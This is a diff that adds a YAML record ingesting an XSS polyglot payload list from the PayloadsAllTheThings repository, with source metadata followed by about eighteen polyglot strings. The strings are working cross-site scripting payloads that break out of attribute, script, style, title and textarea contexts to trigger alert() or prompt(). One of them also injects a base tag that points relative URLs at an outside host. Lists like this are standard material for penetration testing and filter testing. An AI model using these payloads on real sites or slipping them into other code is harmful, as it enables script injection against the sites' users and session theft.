@@ -1,0 +1,34 @@
+id: patt/XSS Injection/Intruders/XSS_Polyglots.txt
+title: Xss Polyglots
+category: Payloads
+tool: null
+vuln_class: XSS Injection
+tags:
+- patt
+- xss-injection
+source_repo: PayloadsAllTheThings
+source_path: XSS Injection/Intruders/XSS_Polyglots.txt
+source_url: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/Intruders/XSS_Polyglots.txt
+source_license: MIT
+upstream_hash: 9f6c3b5e327827b24bd30f7786fd4e0834a13ea5d3ebceee401e0d63f4e754eb
+ingest_hash: e17a0dfdd1b90578a5425f9485e5e3d1f6e635cdd14a7428c1b798d1de51ee03
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+  ';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
+  “ onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
+  '">><marquee></marquee>"></plaintext\></|\><plaintext/onmouseover=prompt(1)><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->"></script><script>alert(1)</script>">'">
+  javascript://'/</title></style></textarea></script>--><p" onclick=alert()//>*/alert()/*
+  javascript://--></script></title></style>"/</textarea>*/<alert()/*' onclick=alert()//>a
+  javascript://</title>"/</script></style></textarea/-->*/<alert()/*' onclick=alert()//>/
+  javascript://</title></style></textarea>--></script><a"//' onclick=alert()//>*/alert()/*
+  javascript://'//" --></textarea></style></script></title><b onclick= alert()//>*/alert()/*
+  javascript://</title></textarea></style></script --><li '//" '*/alert()/*', onclick=alert()//
+  javascript:alert()//--></script></textarea></style></title><a"//' onclick=alert()//>*/alert()/*
+  --></script></title></style>"/</textarea><a' onclick=alert()//>*/alert()/*
+  /</title/'/</style/</script/</textarea/--><p" onclick=alert()//>*/alert()/*
+  javascript://--></title></style></textarea></script><svg "//' onclick=alert()//
+  /</title/'/</style/</script/--><p" onclick=alert()//>*/alert()/*
+  JavaScript://%250Aalert?.(1)//'/*\'/*"/*\"/*`/*\`/*%26apos;)/*<!--></Title/</Style/</Script/</textArea/</iFrame/</noScript>\74k<K/contentEditable/autoFocus/OnFocus=/*${/*/;{/**/(alert)(1)}//><Base/Href=//X55.is\76-->
